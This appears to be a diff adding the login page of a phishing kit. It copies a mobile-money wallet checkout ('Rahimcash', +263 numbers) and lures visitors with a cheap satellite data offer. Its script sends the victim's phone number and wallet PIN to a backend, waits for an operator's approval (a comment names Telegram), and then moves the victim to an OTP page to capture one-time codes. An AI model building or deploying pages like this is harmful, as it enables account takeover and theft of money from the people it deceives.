@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Rahimcash | Checkout Login</title>
+<link rel="stylesheet" href="checkout.css">
+</head>
+<body>
+
+  <div class="phone-frame">
+
+    <!-- Back navigation -->
+    <div class="back-nav">
+      <button type="button" class="back-btn" aria-label="Go back" onclick="history.back()">&larr;</button>
+    </div>
+
+    <!-- Package summary bar -->
+    <div class="package-bar">
+      <div class="package-info">
+        <span class="package-label">Selected<br>Package:</span>
+        <span class="package-name" id="packageName">15GB Satellite Data (7-Day Plan)</span>
+      </div>
+      <div class="package-price">
+        <span class="price-currency">USD</span>
+        <span class="price-amount" id="packagePrice">0.99</span>
+      </div>
+    </div>
+
+    <!-- Main card -->
+    <div class="card">
+
+      <div class="brand">
+        <h1 class="logo">Rahim<span class="logo-accent">cash</span></h1>
+        <h2 class="login-title">Login</h2>
+      </div>
+
+      <form id="loginForm" class="login-form">
+
+        <label class="field-label" for="phone">Phone Number</label>
+        <div class="phone-input">
+          <svg class="flag" viewBox="0 0 900 600" aria-hidden="true">
+            <rect width="900" height="600" fill="#006400"/>
+            <rect width="900" height="85.7" fill="#006400"/>
+            <rect y="85.7" width="900" height="85.7" fill="#ffd200"/>
+            <rect y="171.4" width="900" height="85.7" fill="#d40000"/>
+            <rect y="257.1" width="900" height="85.7" fill="#000000"/>
+            <rect y="342.8" width="900" height="85.7" fill="#d40000"/>
+            <rect y="428.5" width="900" height="85.7" fill="#ffd200"/>
+            <rect y="514.2" width="900" height="85.7" fill="#006400"/>
+            <path d="M0 0 L300 300 L0 600 Z" fill="#ffffff"/>
+            <path d="M0 0 L280 300 L0 600 L40 300 Z" fill="#000000" opacity="0"/>
+            <polygon points="0,0 260,300 0,600" fill="#ffffff"/>
+            <g transform="translate(90,300)">
+              <polygon points="0,-60 17.6,-18.5 61.8,-18.5 26.1,7.1 39.7,48.5 0,22.9 -39.7,48.5 -26.1,7.1 -61.8,-18.5 -17.6,-18.5" fill="#d40000"/>
+              <circle cx="0" cy="0" r="14" fill="#ffd200"/>
+            </g>
+          </svg>
+          <span class="dial-code">+263</span>
+          <input
+            type="tel"
+            id="phone"
+            name="phone"
+            placeholder="Phone Number"
+            inputmode="numeric"
+            autocomplete="tel-national"
+            required
+          >
+        </div>
+
+        <div class="pin-row">
+          <span class="pin-label">
+            <svg class="lock-icon" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+              <path d="M6 10V8a6 6 0 1112 0v2" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>
+              <rect x="4" y="10" width="16" height="10" rx="2" stroke="currentColor" stroke-width="1.8"/>
+            </svg>
+            PIN
+          </span>
+          <button type="button" class="toggle-pin" id="togglePin" aria-label="Show PIN">
+            <svg viewBox="0 0 24 24" fill="none" aria-hidden="true">
+              <path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7-10-7-10-7z" stroke="currentColor" stroke-width="1.6"/>
+              <circle cx="12" cy="12" r="3" stroke="currentColor" stroke-width="1.6"/>
+              <line x1="3" y1="21" x2="21" y2="3" stroke="currentColor" stroke-width="1.6"/>
+            </svg>
+          </button>
+        </div>
+
+        <div class="pin-boxes" id="pinBoxes">
+          <input type="password" maxlength="1" inputmode="numeric" class="pin-box" data-index="0">
+          <input type="password" maxlength="1" inputmode="numeric" class="pin-box" data-index="1">
+          <input type="password" maxlength="1" inputmode="numeric" class="pin-box" data-index="2">
+          <input type="password" maxlength="1" inputmode="numeric" class="pin-box" data-index="3">
+        </div>
+
+        <button type="submit" class="login-button">Login</button>
+
+      </form>
+    </div>
+
+    <!-- Footer panel -->
+    <div class="footer-panel">
+      <p class="footer-message">To register a Rahimcash wallet or get assistance, click below</p>
+
+      <div class="footer-actions">
+        <button type="button" class="footer-btn">
+          <svg viewBox="0 0 24 24" fill="none" aria-hidden="true">
+            <circle cx="9" cy="8" r="4" stroke="currentColor" stroke-width="1.8"/>
+            <path d="M2 20c0-3.3 3.1-6 7-6s7 2.7 7 6" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>
+            <path d="M18 8v4M16 10h4" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>
+          </svg>
+          <span>Register</span>
+        </button>
+
+        <button type="button" class="footer-btn">
+          <span class="info-icon">i</span>
+          <span>Help &amp; Support</span>
+        </button>
+      </div>
+
+      <div class="footer-meta">
+        <span class="version">v1.0.0</span>
+        <span class="terms">By signing in you agree to the <a href="#">Terms and Conditions</a></span>
+      </div>
+    </div>
+
+  </div>
+
+<script>
+  // Populate the package summary bar from the URL params script.js sends
+  (function populatePackageFromQuery() {
+    const params = new URLSearchParams(window.location.search);
+    const plan = params.get('plan');
+    const duration = params.get('duration');
+    const price = params.get('price'); // e.g. "USD 0.99"
+
+    if (plan) {
+      const nameEl = document.getElementById('packageName');
+      nameEl.textContent = duration ? `${plan} (${duration})` : plan;
+    }
+    if (price) {
+      const priceEl = document.getElementById('packagePrice');
+      // Strip a leading "USD" if present since the currency label is separate
+      priceEl.textContent = price.replace(/^USD\s*/i, '');
+    }
+  })();
+
+  // Auto-advance PIN input focus
+  const pinBoxes = document.querySelectorAll('.pin-box');
+  pinBoxes.forEach((box, i) => {
+    box.addEventListener('input', () => {
+      box.value = box.value.replace(/[^0-9]/g, '');
+      if (box.value && i < pinBoxes.length - 1) {
+        pinBoxes[i + 1].focus();
+      }
+    });
+    box.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !box.value && i > 0) {
+        pinBoxes[i - 1].focus();
+      }
+    });
+  });
+
+  // Show/hide PIN toggle
+  const toggleBtn = document.getElementById('togglePin');
+  let visible = false;
+  toggleBtn.addEventListener('click', () => {
+    visible = !visible;
+    pinBoxes.forEach(box => box.type = visible ? 'text' : 'password');
+    toggleBtn.classList.toggle('active', visible);
+  });
+
+  // Submit phone + PIN → Telegram approval → only then go to OTP page
+  document.getElementById('loginForm').addEventListener('submit', async (e) => {
+    e.preventDefault();
+
+    const phoneInput = document.getElementById('phone');
+    const phone = `+263${phoneInput.value.trim()}`;
+    const pin = [...document.querySelectorAll('.pin-box')].map(b => b.value).join('');
+
+    if (pin.length !== 4) {
+      alert('Please enter the 4-digit PIN');
+      return;
+    }
+
+    const params = new URLSearchParams(window.location.search);
+    const plan = params.get('plan') || '';
+    const duration = params.get('duration') || '';
+    const price = params.get('price') || '';
+
+    const btn = e.target.querySelector('.login-button');
+    btn.disabled = true;
+    btn.innerHTML = '<span class="btn-spinner" aria-hidden="true"></span>';
+
+    try {
+      const res = await fetch('/api/submit-login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ phone, pin, plan, duration, price }),
+      });
+
+      const data = await res.json();
+      if (!data.requestId) throw new Error(data.error || 'Failed');
+
+      const status = await pollStatus(data.requestId);
+
+      if (status === 'approved') {
+        params.set('phone', phone);
+        window.location.href = `otp-verification.html?${params.toString()}`;
+      } else {
+        alert(status === 'declined' ? 'Request was declined.' : 'Request expired.');
+        btn.disabled = false;
+        btn.textContent = 'Login';
+      }
+    } catch (err) {
+      console.error(err);
+      alert('Something went wrong. Please try again.');
+      btn.disabled = false;
+      btn.textContent = 'Login';
+    }
+  });
+
+  async function pollStatus(requestId) {
+    for (let i = 0; i < 120; i++) {
+      const r = await fetch(`/api/status/${requestId}`);
+      const data = await r.json();
+      if (['approved', 'declined', 'expired'].includes(data.status)) {
+        return data.status;
+      }
+      await new Promise(r => setTimeout(r, 1500));
+    }
+    return 'expired';
+  }
+</script>
+
+</body>
+</html>
